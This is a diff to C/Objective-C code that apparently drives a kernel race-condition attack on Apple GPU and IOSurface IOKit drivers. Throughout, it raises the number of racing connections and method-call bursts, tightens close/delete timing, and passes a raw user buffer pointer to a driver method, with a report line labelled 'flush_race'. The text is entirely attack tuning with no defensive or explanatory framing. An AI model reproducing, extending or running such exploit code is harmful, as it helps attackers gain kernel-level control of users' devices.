@@ -2398,7 +2398,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                     kern_return_t srFirstClsErr = KERN_SUCCESS, srFirstDelErr = KERN_SUCCESS, srPostDelKr = KERN_SUCCESS;
                     dispatch_queue_t sQ = dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0);
                     dispatch_group_t sGrp = dispatch_group_create();
-                    for (int sri = 0; sri < 16; sri++) {
+                    for (int sri = 0; sri < 24; sri++) {
                         kp_io_connect_t sConn = 0;
                         if (io->serviceOpen(gpuSvc, mach_task_self(), 1, &sConn) != KERN_SUCCESS || !sConn) continue;
                         uint8_t *sCqIn = (uint8_t *)calloc(1, cqHitSz);
@@ -2459,7 +2459,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                     const int srDelays[6] = { 0, 0, 1, 1, 2, 3 };
                                     int sDelay = srDelays[(sri >> 1) % 6];
                                     if (sDelay > 0) usleep((useconds_t)sDelay);
-                                    for (int qbi = 0; qbi < 6; qbi++) {
+                                    for (int qbi = 0; qbi < 8; qbi++) {
                                         kern_return_t bkr = io->callMethod(sConn, 25, sSc25, 4, sCbIn, subHitSz, &sOut25, &sOc25, NULL, NULL);
                                         if (qbi == 0) thSubKr = bkr;
                                         if (bkr == KERN_SUCCESS) thBurstOk++;
@@ -2468,7 +2468,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                 while (atomic_load_explicit(&sGate, memory_order_acquire) < 1) {
                                 }
                                 atomic_store_explicit(&sGate, 2, memory_order_release);
-                                int closeStagger = ((sri >> 1) & 3) * 3 + 2;
+                                int closeStagger = ((sri >> 1) & 3) * 2 + 1;
                                 if ((sri & 1) && closeStagger > 0) usleep((useconds_t)closeStagger);
                                 if (sri & 1) {
                                     uint64_t delSCq = (uint64_t)sCqId;
@@ -3764,10 +3764,10 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                     kern_return_t iosaFirstErr = KERN_SUCCESS;
                     kern_return_t diagPreKr = (kern_return_t)0xe00002c7, diagPostKr = (kern_return_t)0xe00002c7;
                     uint64_t diagPreW0 = 0, diagPostW0 = 0;
-                    uint8_t iosaDiagBuf[256] = {0};
-                    size_t iosaDiagSz = sizeof(iosaDiagBuf);
-                    diagPreKr = io->callMethod(m2C5, 8, NULL, 0, NULL, 0, NULL, NULL, iosaDiagBuf, &iosaDiagSz);
-                    if (diagPreKr == KERN_SUCCESS && iosaDiagSz >= 8) memcpy(&diagPreW0, iosaDiagBuf, 8);
+                    uint8_t iosaDiagBuf[65536] = {0};
+                    uint64_t iosaDiagPtr = (uint64_t)(uintptr_t)iosaDiagBuf;
+                    diagPreKr = io->callMethod(m2C5, 8, NULL, 0, &iosaDiagPtr, sizeof(iosaDiagPtr), NULL, NULL, NULL, NULL);
+                    if (diagPreKr == KERN_SUCCESS) memcpy(&diagPreW0, iosaDiagBuf, 8);
                     IOSurfaceRef rDstA = IOSurfaceCreate((__bridge CFDictionaryRef)bgra64Props);
                     IOSurfaceRef rDstB = IOSurfaceCreate((__bridge CFDictionaryRef)bgra64Props);
                     if (rDstA && rDstB) {
@@ -3794,9 +3794,8 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                     if (rDstA) CFRelease(rDstA);
                     if (rDstB) CFRelease(rDstB);
                     memset(iosaDiagBuf, 0, sizeof(iosaDiagBuf));
-                    iosaDiagSz = sizeof(iosaDiagBuf);
-                    diagPostKr = io->callMethod(m2C5, 8, NULL, 0, NULL, 0, NULL, NULL, iosaDiagBuf, &iosaDiagSz);
-                    if (diagPostKr == KERN_SUCCESS && iosaDiagSz >= 8) memcpy(&diagPostW0, iosaDiagBuf, 8);
+                    diagPostKr = io->callMethod(m2C5, 8, NULL, 0, &iosaDiagPtr, sizeof(iosaDiagPtr), NULL, NULL, NULL, NULL);
+                    if (diagPostKr == KERN_SUCCESS) memcpy(&diagPostW0, iosaDiagBuf, 8);
                     [report appendFormat:@"  IOSA flush_race: ok=%d err=%d:0x%x diag=(pre=0x%x:0x%llx,post=0x%x:0x%llx)\n",
                      iosaOk, iosaErr, (unsigned)iosaFirstErr,
                      (unsigned)diagPreKr, diagPreW0, (unsigned)diagPostKr, diagPostW0];
